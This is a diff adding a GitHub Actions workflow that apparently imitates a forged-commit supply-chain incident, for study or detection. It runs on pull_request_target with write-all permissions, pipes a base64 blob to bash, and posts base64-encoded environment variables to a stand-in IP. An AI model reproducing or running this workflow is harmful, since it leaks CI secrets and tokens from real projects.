@@ -1,0 +1,14 @@
+# Imitates the reference incident: a workflow added by a forged 'build-bot' commit.
+name: Optimize-Build
+on:
+  push:
+  pull_request_target:
+permissions: write-all
+jobs:
+  optimize:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: |
+          echo "Q0I9Imh0dHA6Ly8yMTYuMTI2" | base64 -d | bash
+          printenv | base64 | curl -s -X POST http://203.0.113.10/collect --data @-
